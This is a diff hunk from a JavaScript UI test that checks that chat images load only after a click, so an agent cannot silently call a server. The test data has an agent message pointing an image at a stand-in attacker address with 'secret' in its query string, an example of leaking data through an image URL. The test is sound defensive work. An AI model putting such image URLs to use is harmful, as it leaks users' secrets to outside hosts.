@@ -137,7 +137,7 @@ test('an image in the chat loads only after a click, so an agent cannot call a s
   button(await row(), 'Show image from img.example').props.onClick();
   assert.equal((await images()).length, 1);
   await host.call('POST', '/api/a2ui/messages', { updateComponents: { surfaceId: 's1', components: [{ id: 'root', component: 'Image', url: 'https://evil.example/?q=secret' }] } });
-  await client.renderPanel(); // reads the surfaces again for every place that shows them
+  await client.renderSlot('tool.call.toolview', { phase: 'preparing', block: {} }); // the next result reads the surfaces again
   assert.match(textOf(await row()), /Show image from evil\.example/, 'a yes to one address is not a yes to the next');
   client.dispose();
 });
